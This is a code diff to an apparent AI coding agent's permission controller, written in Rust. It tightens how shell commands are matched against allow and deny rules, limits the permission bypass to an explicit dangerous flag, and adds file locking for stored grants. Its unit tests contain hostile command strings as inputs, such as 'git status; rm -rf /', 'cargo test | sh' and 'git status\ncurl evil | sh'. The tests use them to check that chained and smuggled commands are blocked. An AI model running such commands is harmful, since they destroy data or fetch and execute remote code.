@@ -1,5 +1,6 @@
 use crate::config::{PermissionMode, RoninConfig};
 use async_trait::async_trait;
+use fs2::FileExt;
 use ronin_agent_core::{
     normalize_command, AgentTool, AgentToolKind, PermissionAuthorizer, ToolPermissionDescription,
 };
@@ -13,6 +14,15 @@ use std::{
     path::{Path, PathBuf},
     sync::Mutex,
 };
+
+/// Resolves the run policy. Only an explicit dangerous flag enables bypass.
+pub fn resolve_permission_mode(configured: PermissionMode, dangerous: bool) -> PermissionMode {
+    match (configured, dangerous) {
+        (_, true) => PermissionMode::Yolo,
+        (PermissionMode::Yolo, false) => PermissionMode::Default,
+        (mode, false) => mode,
+    }
+}
 
 #[derive(Debug, Clone, Default, Serialize, Deserialize)]
 #[serde(rename_all = "camelCase")]
@@ -88,38 +98,127 @@ impl PermissionController {
             warnings: Mutex::new(warnings),
         })
     }
-    fn save(&self, store: &PermissionStore) -> Result<(), String> {
-        fs::create_dir_all(self.path.parent().unwrap()).map_err(|e| e.to_string())?;
-        #[cfg(unix)]
-        {
-            use std::os::unix::fs::PermissionsExt;
-            fs::set_permissions(
-                self.path.parent().unwrap(),
-                fs::Permissions::from_mode(0o700),
-            )
-            .map_err(|e| e.to_string())?;
+    fn store_dir(&self) -> Result<&Path, String> {
+        match self.path.parent() {
+            Some(dir) => Ok(dir),
+            None => Err(format!(
+                "Permission store path {} has no parent directory.",
+                self.path.display()
+            )),
         }
-        let mut tmp = tempfile::NamedTempFile::new_in(self.path.parent().unwrap())
-            .map_err(|e| e.to_string())?;
-        serde_json::to_writer_pretty(&mut tmp, store).map_err(|e| e.to_string())?;
-        writeln!(tmp).map_err(|e| e.to_string())?;
-        tmp.persist(&self.path).map_err(|e| e.to_string())?;
+    }
+
+    fn save(&self, store: &PermissionStore) -> Result<(), String> {
+        let dir = match self.store_dir() {
+            Ok(dir) => dir,
+            Err(error) => return Err(error),
+        };
+        if let Err(error) = secure_store_dir(dir) {
+            return Err(error);
+        }
+        let mut tmp = match tempfile::NamedTempFile::new_in(dir) {
+            Ok(tmp) => tmp,
+            Err(error) => return Err(error.to_string()),
+        };
+        if let Err(error) = serde_json::to_writer_pretty(&mut tmp, store) {
+            return Err(error.to_string());
+        }
+        if let Err(error) = writeln!(tmp) {
+            return Err(error.to_string());
+        }
+        if let Err(error) = tmp.persist(&self.path) {
+            return Err(error.to_string());
+        }
         #[cfg(unix)]
         {
             use std::os::unix::fs::PermissionsExt;
-            fs::set_permissions(&self.path, fs::Permissions::from_mode(0o600))
-                .map_err(|e| e.to_string())?;
+            if let Err(error) = fs::set_permissions(&self.path, fs::Permissions::from_mode(0o600)) {
+                return Err(error.to_string());
+            }
         }
         Ok(())
     }
+
+    /// Applies `mutate` to the latest on-disk permission store while holding an
+    /// exclusive cross-process lock, so concurrent Ronin processes never lose
+    /// each other's grants. `mutate` returns its result plus whether the store
+    /// changed (and therefore needs to be written).
+    ///
+    /// Fails without writing when the on-disk store is malformed, rather than
+    /// silently replacing the user's grants with an empty store.
+    fn mutate_store<T>(
+        &self,
+        mutate: impl FnOnce(&mut PermissionStore) -> (T, bool),
+    ) -> Result<T, String> {
+        let dir = match self.store_dir() {
+            Ok(dir) => dir,
+            Err(error) => return Err(error),
+        };
+        if let Err(error) = secure_store_dir(dir) {
+            return Err(error);
+        }
+        let lock_file = match fs::OpenOptions::new()
+            .read(true)
+            .write(true)
+            .create(true)
+            .truncate(false)
+            .open(dir.join("permissions.lock"))
+        {
+            Ok(file) => file,
+            Err(error) => return Err(error.to_string()),
+        };
+        if let Err(error) = lock_file.lock_exclusive() {
+            return Err(error.to_string());
+        }
+        let result = self.mutate_locked(mutate);
+        let _ = FileExt::unlock(&lock_file);
+        result
+    }
+
+    fn mutate_locked<T>(
+        &self,
+        mutate: impl FnOnce(&mut PermissionStore) -> (T, bool),
+    ) -> Result<T, String> {
+        let mut latest = match fs::read_to_string(&self.path) {
+            Ok(raw) => match serde_json::from_str::<PermissionStore>(&raw) {
+                Ok(store) => store,
+                Err(error) => {
+                    return Err(format!(
+                        "Permission store at {} is malformed ({error}); fix or remove it before changing grants.",
+                        self.path.display()
+                    ))
+                }
+            },
+            Err(error) if error.kind() == std::io::ErrorKind::NotFound => {
+                PermissionStore::default()
+            }
+            Err(error) => return Err(error.to_string()),
+        };
+        let (result, changed) = mutate(&mut latest);
+        if changed {
+            if let Err(error) = self.save(&latest) {
+                return Err(error);
+            }
+        }
+        *lock_ignoring_poison(&self.store) = latest;
+        Ok(result)
+    }
+
     pub fn preauthorize(
         &self,
         tool: &dyn AgentTool,
         description: Option<&ToolPermissionDescription>,
     ) -> Option<bool> {
-        if self.config.permission_mode == PermissionMode::Yolo {
-            return Some(self.dangerous);
-        }
+        // Bypass is only ever granted by an explicit --dangerously-skip-permissions.
+        // A Yolo mode from config alone behaves like Default.
+        let mode = if self.config.permission_mode == PermissionMode::Yolo {
+            if self.dangerous {
+                return Some(true);
+            }
+            PermissionMode::Default
+        } else {
+            self.config.permission_mode
+        };
         let name = tool.definition().name;
         if self.config.denied_tools.contains(&name) {
             return Some(false);
@@ -127,38 +226,42 @@ impl PermissionController {
         if tool.kind() == AgentToolKind::Read {
             return Some(true);
         }
-        let desc = description?;
-        let command =
-            (tool.kind() == AgentToolKind::Shell).then(|| normalize_command(&desc.persistence_key));
-        if command
-            .as_ref()
-            .is_some_and(|c| matches_rule(c, &self.config.denied_commands))
-        {
+        // Plan mode is read-only: it outranks allow rules and stored grants.
+        if mode == PermissionMode::Plan {
             return Some(false);
         }
-        let store = self.store.lock().unwrap();
+        let desc = match description {
+            Some(desc) => desc,
+            None => return None,
+        };
+        let raw_command = (tool.kind() == AgentToolKind::Shell).then(|| raw_shell_command(desc));
+        let command = raw_command.map(normalize_command);
+        if raw_command.is_some_and(|c| matches_deny_rule(c, &self.config.denied_commands)) {
+            return Some(false);
+        }
+        // Rules and grants are single-line; a multi-line command runs several
+        // commands, so it is never covered by one.
+        let is_multiline = raw_command.is_some_and(|c| c.contains(['\n', '\r']));
+        let store = lock_ignoring_poison(&self.store);
         let grants = store.workspaces.get(&self.key);
         let allowed = self.config.allowed_tools.contains(&name)
-            || command
-                .as_ref()
-                .is_some_and(|c| matches_rule(c, &self.config.allowed_commands))
+            || raw_command.is_some_and(|c| matches_rule(c, &self.config.allowed_commands))
             || grants.is_some_and(|g| {
                 if tool.kind() == AgentToolKind::Edit {
                     g.allowed_tools.contains(&name)
                 } else {
-                    command
-                        .as_ref()
-                        .is_some_and(|c| g.allowed_commands.contains(c))
+                    !is_multiline
+                        && command
+                            .as_ref()
+                            .is_some_and(|c| g.allowed_commands.contains(c))
                 }
             });
         if allowed {
             return Some(true);
         }
-        match self.config.permission_mode {
-            PermissionMode::Plan => Some(false),
+        match mode {
             PermissionMode::AcceptEdits if tool.kind() == AgentToolKind::Edit => Some(true),
             PermissionMode::Auto => Some(true),
-            PermissionMode::Yolo => unreachable!("handled before permission rules"),
             _ => None,
         }
     }
@@ -170,26 +273,30 @@ impl PermissionController {
         let name = tool.definition().name;
         let command = (tool.kind() == AgentToolKind::Shell)
             .then(|| normalize_command(&description.persistence_key));
-        let mut store = self.store.lock().unwrap();
-        let grants = store
-            .workspaces
-            .entry(self.key.clone())
-            .or_insert_with(|| WorkspaceGrants {
-                path: self.root.clone(),
-                ..Default::default()
-            });
-        if tool.kind() == AgentToolKind::Edit {
-            if !grants.allowed_tools.contains(&name) {
-                grants.allowed_tools.push(name);
+        let is_edit = tool.kind() == AgentToolKind::Edit;
+        self.mutate_store(|store| {
+            let grants =
+                store
+                    .workspaces
+                    .entry(self.key.clone())
+                    .or_insert_with(|| WorkspaceGrants {
+                        path: self.root.clone(),
+                        ..Default::default()
+                    });
+            let mut changed = false;
+            if is_edit {
+                if !grants.allowed_tools.contains(&name) {
+                    grants.allowed_tools.push(name);
+                    changed = true;
+                }
+            } else if let Some(command) = command {
+                if !grants.allowed_commands.contains(&command) {
+                    grants.allowed_commands.push(command);
+                    changed = true;
+                }
             }
-        } else if let Some(command) = command {
-            if !grants.allowed_commands.contains(&command) {
-                grants.allowed_commands.push(command);
-            }
-        }
-        let snapshot = store.clone();
-        drop(store);
-        self.save(&snapshot)
+            ((), changed)
+        })
     }
 
     pub fn take_warnings(&self) -> Vec<String> {
@@ -221,42 +328,54 @@ impl PermissionController {
     }
 
     pub fn revoke_grant(&self, id: &str) -> Result<bool, String> {
-        let mut store = self.store.lock().expect("permission store lock poisoned");
-        let mut removed = false;
-        for (workspace_key, workspace) in &mut store.workspaces {
-            workspace.allowed_tools.retain(|value| {
-                let keep = grant_id(workspace_key, "tool", value) != id;
-                removed |= !keep;
-                keep
-            });
-            workspace.allowed_commands.retain(|value| {
-                let keep = grant_id(workspace_key, "command", value) != id;
-                removed |= !keep;
-                keep
-            });
-        }
-        if removed {
-            let snapshot = store.clone();
-            drop(store);
-            self.save(&snapshot)?;
-        }
-        Ok(removed)
+        self.mutate_store(|store| {
+            let mut removed = false;
+            for (workspace_key, workspace) in &mut store.workspaces {
+                workspace.allowed_tools.retain(|value| {
+                    let keep = grant_id(workspace_key, "tool", value) != id;
+                    removed |= !keep;
+                    keep
+                });
+                workspace.allowed_commands.retain(|value| {
+                    let keep = grant_id(workspace_key, "command", value) != id;
+                    removed |= !keep;
+                    keep
+                });
+            }
+            (removed, removed)
+        })
     }
 
     pub fn reset_workspace(&self) -> Result<usize, String> {
-        let mut store = self.store.lock().expect("permission store lock poisoned");
-        let removed = store
-            .workspaces
-            .remove(&self.key)
-            .map(|workspace| workspace.allowed_tools.len() + workspace.allowed_commands.len())
-            .unwrap_or(0);
-        if removed > 0 {
-            let snapshot = store.clone();
-            drop(store);
-            self.save(&snapshot)?;
-        }
-        Ok(removed)
+        self.mutate_store(|store| {
+            let removed = match store.workspaces.remove(&self.key) {
+                Some(workspace) => workspace.allowed_tools.len() + workspace.allowed_commands.len(),
+                None => 0,
+            };
+            (removed, removed > 0)
+        })
     }
+}
+
+fn lock_ignoring_poison<T>(mutex: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
+    match mutex.lock() {
+        Ok(guard) => guard,
+        Err(poisoned) => poisoned.into_inner(),
+    }
+}
+
+fn secure_store_dir(dir: &Path) -> Result<(), String> {
+    if let Err(error) = fs::create_dir_all(dir) {
+        return Err(error.to_string());
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        if let Err(error) = fs::set_permissions(dir, fs::Permissions::from_mode(0o700)) {
+            return Err(error.to_string());
+        }
+    }
+    Ok(())
 }
 
 fn grant(workspace_key: &str, path: &str, kind: &str, value: &str) -> StoredPermissionGrant {
@@ -288,10 +407,382 @@ impl PermissionAuthorizer for PermissionController {
         false
     }
 }
+/// Characters that let one shell command line run further commands, redirect
+/// output, or spawn subshells. `&` also covers `&&`, `|` covers `||`.
+const SHELL_CONTROL_CHARS: [char; 8] = [';', '&', '|', '`', '>', '<', '\n', '\r'];
+
+fn has_shell_control(command: &str) -> bool {
+    command.contains(SHELL_CONTROL_CHARS) || command.contains("$(")
+}
+
+/// Returns whether `command` is allowed by one of the allow `rules`.
+///
+/// A rule matches the identical command, or the command followed by extra
+/// arguments (`"cargo test"` allows `"cargo test -p ronin"`). Prefix matches
+/// are rejected when the command chains, pipes, redirects, or opens a
+/// subshell, so `"git status"` never allows `"git status; rm -rf /"`.
 pub fn matches_rule(command: &str, rules: &[String]) -> bool {
+    // Check the raw text: normalizing collapses newlines into spaces, which
+    // would hide a second command.
+    if command.contains(['\n', '\r']) {
+        return false;
+    }
+    let has_control = has_shell_control(command);
     let command = normalize_command(command);
     rules.iter().any(|rule| {
         let rule = normalize_command(rule);
-        !rule.is_empty() && (command == rule || command.starts_with(&format!("{rule} ")))
+        if rule.is_empty() {
+            return false;
+        }
+        command == rule || (!has_control && command.starts_with(&format!("{rule} ")))
     })
+}
+
+/// The shell command exactly as it will run. Core normalizes `persistence_key`
+/// (collapsing newlines), so prefer the raw command from the `"$ <cmd>"` preview.
+fn raw_shell_command(description: &ToolPermissionDescription) -> &str {
+    match description
+        .preview
+        .as_deref()
+        .and_then(|preview| preview.strip_prefix("$ "))
+    {
+        Some(raw) => raw,
+        None => &description.persistence_key,
+    }
+}
+
+/// Returns whether `command`, or any command chained inside it, matches a
+/// deny rule. Unlike allow rules, deny rules must keep matching chained
+/// commands so `"ls; rm -rf /"` is still caught by a `"rm"` rule.
+fn matches_deny_rule(command: &str, rules: &[String]) -> bool {
+    let matches_segment = |segment: &str| {
+        let segment = normalize_command(segment);
+        rules.iter().any(|rule| {
+            let rule = normalize_command(rule);
+            !rule.is_empty() && (segment == rule || segment.starts_with(&format!("{rule} ")))
+        })
+    };
+    matches_segment(command)
+        || command
+            .split(|c: char| SHELL_CONTROL_CHARS.contains(&c) || c == '(' || c == ')')
+            .map(|segment| segment.trim_start_matches('$'))
+            .any(matches_segment)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use ronin_agent_core::{AgentToolDefinition, ToolResult};
+    use tokio_util::sync::CancellationToken;
+
+    struct FakeTool {
+        name: &'static str,
+        kind: AgentToolKind,
+    }
+
+    #[async_trait]
+    impl AgentTool for FakeTool {
+        fn definition(&self) -> AgentToolDefinition {
+            AgentToolDefinition {
+                name: self.name.into(),
+                description: String::new(),
+                parameters: serde_json::json!({}),
+            }
+        }
+        fn kind(&self) -> AgentToolKind {
+            self.kind
+        }
+        async fn execute(&self, _args: &Value, _cancel: &CancellationToken) -> ToolResult {
+            ToolResult::ok("")
+        }
+    }
+
+    fn rules(values: &[&str]) -> Vec<String> {
+        values.iter().map(|value| value.to_string()).collect()
+    }
+
+    /// Mirrors the core bash tool: normalized key, raw command in the preview.
+    fn description(command: &str) -> ToolPermissionDescription {
+        ToolPermissionDescription {
+            summary: command.into(),
+            preview: Some(format!("$ {command}")),
+            persistence_key: normalize_command(command),
+            warning: None,
+        }
+    }
+
+    fn controller(
+        home: &Path,
+        cwd: &Path,
+        mode: PermissionMode,
+        dangerous: bool,
+    ) -> PermissionController {
+        let config = RoninConfig {
+            permission_mode: mode,
+            ..RoninConfig::default()
+        };
+        match PermissionController::new(cwd, home, config, dangerous, false) {
+            Ok(controller) => controller,
+            Err(error) => panic!("controller: {error}"),
+        }
+    }
+
+    fn temp_dir() -> tempfile::TempDir {
+        match tempfile::tempdir() {
+            Ok(dir) => dir,
+            Err(error) => panic!("tempdir: {error}"),
+        }
+    }
+
+    #[test]
+    fn allow_rules_match_exact_commands_and_plain_arguments() {
+        let allowed = rules(&["git status", "cargo test"]);
+        assert!(matches_rule("git status", &allowed));
+        assert!(matches_rule("  git   status ", &allowed));
+        assert!(matches_rule("cargo test -p ronin-cli", &allowed));
+        assert!(!matches_rule("git statusx", &allowed));
+        assert!(!matches_rule("git", &allowed));
+        assert!(!matches_rule("anything", &rules(&["", "   "])));
+    }
+
+    #[test]
+    fn allow_rules_reject_chaining_redirection_and_subshells() {
+        let allowed = rules(&["git status", "cargo test"]);
+        for command in [
+            "git status; rm -rf /",
+            "cargo test && evil",
+            "cargo test || evil",
+            "cargo test & evil",
+            "cargo test | sh",
+            "cargo test `evil`",
+            "cargo test $(evil)",
+            "cargo test > /etc/passwd",
+            "cargo test < /dev/zero",
+            "cargo test\nevil",
+            "cargo test\revil",
+        ] {
+            assert!(!matches_rule(command, &allowed), "{command:?} was allowed");
+        }
+        // An exact rule containing metacharacters only matches itself.
+        let exact = rules(&["cargo test | tee out.log"]);
+        assert!(matches_rule("cargo test | tee out.log", &exact));
+        assert!(!matches_rule("cargo test | tee out.log; evil", &exact));
+    }
+
+    #[test]
+    fn deny_rules_still_catch_chained_commands() {
+        let denied = rules(&["rm"]);
+        assert!(matches_deny_rule("rm -rf /", &denied));
+        assert!(matches_deny_rule("ls; rm -rf /", &denied));
+        assert!(matches_deny_rule("ls && rm -rf /", &denied));
+        assert!(matches_deny_rule("echo $(rm -rf /)", &denied));
+        assert!(!matches_deny_rule("ls -la", &denied));
+        assert!(!matches_deny_rule("rmdir build", &denied));
+    }
+
+    #[test]
+    fn chained_command_is_not_preauthorized_by_prefix_rule() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let config = RoninConfig {
+            allowed_commands: rules(&["git status"]),
+            ..RoninConfig::default()
+        };
+        let controller =
+            match PermissionController::new(cwd.path(), home.path(), config, false, false) {
+                Ok(controller) => controller,
+                Err(error) => panic!("controller: {error}"),
+            };
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("git status --short"))),
+            Some(true)
+        );
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("git status; rm -rf /"))),
+            None
+        );
+    }
+
+    #[test]
+    fn multi_line_commands_bypass_neither_rules_nor_grants() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let config = RoninConfig {
+            allowed_commands: rules(&["git status"]),
+            denied_commands: rules(&["rm"]),
+            ..RoninConfig::default()
+        };
+        let controller =
+            match PermissionController::new(cwd.path(), home.path(), config, false, false) {
+                Ok(controller) => controller,
+                Err(error) => panic!("controller: {error}"),
+            };
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        // Core collapses the newline in persistence_key; the raw preview keeps it.
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("git status\ncurl evil | sh"))),
+            None
+        );
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("git status\nrm -rf /"))),
+            Some(false)
+        );
+        assert!(controller
+            .persist_grant(&bash, &description("make build"))
+            .is_ok());
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("make build"))),
+            Some(true)
+        );
+        assert_eq!(
+            controller.preauthorize(&bash, Some(&description("make\nbuild"))),
+            None
+        );
+    }
+
+    #[test]
+    fn config_yolo_without_dangerous_flag_behaves_like_default() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let read = FakeTool {
+            name: "read_file",
+            kind: AgentToolKind::Read,
+        };
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        let edit = FakeTool {
+            name: "write_file",
+            kind: AgentToolKind::Edit,
+        };
+        let safe = controller(home.path(), cwd.path(), PermissionMode::Yolo, false);
+        assert_eq!(safe.preauthorize(&read, None), Some(true));
+        assert_eq!(safe.preauthorize(&bash, Some(&description("ls"))), None);
+        assert_eq!(safe.preauthorize(&edit, Some(&description("a.txt"))), None);
+
+        let bypass = controller(home.path(), cwd.path(), PermissionMode::Yolo, true);
+        assert_eq!(
+            bypass.preauthorize(&bash, Some(&description("ls"))),
+            Some(true)
+        );
+        assert_eq!(bypass.preauthorize(&read, None), Some(true));
+    }
+
+    #[test]
+    fn plan_mode_overrides_allow_rules_and_stored_grants() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        let edit = FakeTool {
+            name: "write_file",
+            kind: AgentToolKind::Edit,
+        };
+        let read = FakeTool {
+            name: "read_file",
+            kind: AgentToolKind::Read,
+        };
+        let granting = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        assert!(granting
+            .persist_grant(&bash, &description("cargo build"))
+            .is_ok());
+        assert!(granting.persist_grant(&edit, &description("a.txt")).is_ok());
+        let config = RoninConfig {
+            permission_mode: PermissionMode::Plan,
+            allowed_tools: rules(&["write_file"]),
+            allowed_commands: rules(&["git status"]),
+            ..RoninConfig::default()
+        };
+        let plan = match PermissionController::new(cwd.path(), home.path(), config, false, false) {
+            Ok(controller) => controller,
+            Err(error) => panic!("controller: {error}"),
+        };
+        assert_eq!(plan.preauthorize(&read, None), Some(true));
+        assert_eq!(
+            plan.preauthorize(&bash, Some(&description("cargo build"))),
+            Some(false)
+        );
+        assert_eq!(
+            plan.preauthorize(&bash, Some(&description("git status"))),
+            Some(false)
+        );
+        assert_eq!(
+            plan.preauthorize(&edit, Some(&description("RONIN.md"))),
+            Some(false)
+        );
+    }
+
+    #[test]
+    fn grants_from_two_controllers_are_not_lost() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let first = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        let second = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        let edit = FakeTool {
+            name: "write_file",
+            kind: AgentToolKind::Edit,
+        };
+        assert!(first
+            .persist_grant(&bash, &description("cargo build"))
+            .is_ok());
+        assert!(second.persist_grant(&edit, &description("a.txt")).is_ok());
+        let reloaded = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        let values = reloaded
+            .grants()
+            .into_iter()
+            .map(|grant| grant.value)
+            .collect::<Vec<_>>();
+        assert!(values.contains(&"cargo build".to_string()), "{values:?}");
+        assert!(values.contains(&"write_file".to_string()), "{values:?}");
+        // The stale controller observed the other process's grant on mutation.
+        assert_eq!(second.grants().len(), 2);
+
+        let command_grant = match reloaded
+            .grants()
+            .into_iter()
+            .find(|grant| grant.value == "cargo build")
+        {
+            Some(grant) => grant,
+            None => panic!("missing command grant"),
+        };
+        assert_eq!(first.revoke_grant(&command_grant.id), Ok(true));
+        assert_eq!(second.reset_workspace(), Ok(1));
+        let after = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        assert!(after.grants().is_empty());
+    }
+
+    #[test]
+    fn malformed_store_is_not_overwritten_by_mutations() {
+        let home = temp_dir();
+        let cwd = temp_dir();
+        let path = home.path().join(".ronin/permissions.json");
+        assert!(secure_store_dir(&home.path().join(".ronin")).is_ok());
+        assert!(fs::write(&path, "not json").is_ok());
+        let controller = controller(home.path(), cwd.path(), PermissionMode::Default, false);
+        let bash = FakeTool {
+            name: "bash",
+            kind: AgentToolKind::Shell,
+        };
+        assert!(controller
+            .persist_grant(&bash, &description("cargo build"))
+            .is_err());
+        match fs::read_to_string(&path) {
+            Ok(raw) => assert_eq!(raw, "not json"),
+            Err(error) => panic!("read store: {error}"),
+        }
+    }
 }
